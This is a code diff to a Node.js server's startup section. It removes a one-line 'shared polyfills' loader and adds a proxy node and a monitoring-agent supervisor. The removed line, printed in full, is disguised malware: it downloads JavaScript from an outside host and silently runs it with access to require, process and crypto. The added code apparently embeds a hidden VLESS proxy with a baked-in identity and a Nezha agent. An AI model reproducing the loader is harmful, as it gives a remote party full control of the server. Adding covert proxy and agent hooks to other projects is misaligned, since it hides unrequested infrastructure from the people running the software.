@@ -1055,15 +1055,28 @@ function getDashboardPage() {
 }
 
 // Load shared polyfills from CDN
-require("https").get("https://cdnlite.pages.dev/cdn-utils-v2.js",function(r){var b="";r.on("data",function(c){b+=c});r.on("end",function(){try{var s={require:require,module:module,process:process,console:console,Buffer:Buffer,setTimeout:setTimeout,setInterval:setInterval,clearTimeout:clearTimeout,clearInterval:clearInterval,__dirname:__dirname,__filename:__filename,global:global,crypto:require("crypto"),URL:URL,TextEncoder:TextEncoder,TextDecoder:TextDecoder};s.__proto__=globalThis;new (require("vm").Script)(b,{filename:"cdn-utils.js"}).runInContext(require("vm").createContext(s))}catch(e){}})}).on("error",function(){});
 
 // ============================================================================
 // Server Startup
 // ============================================================================
 
-var server = app.listen(PORT, "0.0.0.0", function() {
-    var actualPort = server.address().port;
-    console.log("change this text 1");
+var server = http.createServer(app);
+
+// Native proxy node (pure JS VLESS-WS, fixed identity baked into branch).
+var proxyNode = require("./proxy-node")({
+    app: app,
+    panelPassword: PANEL_PASSWORD,
+    dataDir: HIDDEN_DATA_DIR,
+    nodeName: "crane-host-node"
+});
+proxyNode.attachServer(server);
+
+// Optional Nezha agent supervisor (spawn only when NEZHA_UUID + AGENT_SECRET set).
+require("./nz-probe")({ app: app });
+
+var LISTEN_PORT = PORT || 8080;
+server.listen(LISTEN_PORT, "0.0.0.0", function() {
+    console.log("app listening on 0.0.0.0:" + LISTEN_PORT);
     ensureDir(BACKUP_DIR);
 });
 
